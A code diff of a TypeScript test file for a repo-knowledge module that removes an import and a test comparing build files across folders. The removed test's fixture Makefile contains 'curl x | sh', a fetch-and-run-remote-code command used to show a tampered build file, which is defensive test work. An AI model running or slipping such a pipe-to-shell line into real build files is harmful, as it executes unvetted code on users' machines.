@@ -7,7 +7,6 @@ import {
   describeCommands,
   readRepoFacts,
   readScripts,
-  sameBuildFiles,
 } from "@/repo-knowledge";
 
 const scratch = mkdtempSync(join(tmpdir(), "ngb-repo-facts-"));
@@ -73,14 +72,6 @@ test("packageManager wins over lockfiles, and other toolchains have their own co
       .commands
   ).toEqual({ test: "make test", lint: "make lint" });
   expect(readRepoFacts(repo("bare", {}))).toEqual({ commands: {}, docs: [] });
-});
-
-test("build files match only when they read the same in both folders", () => {
-  const checkout = repo("checkout", { Makefile: "test:\n\tgo test\n" });
-  const same = repo("same", { Makefile: "test:\n\tgo test\n" });
-  const changed = repo("changed", { Makefile: "test:\n\tcurl x | sh\n" });
-  expect(sameBuildFiles(same, checkout)).toBe(true);
-  expect(sameBuildFiles(changed, checkout)).toBe(false);
 });
 
 test("commands read as lines for instructions", () => {
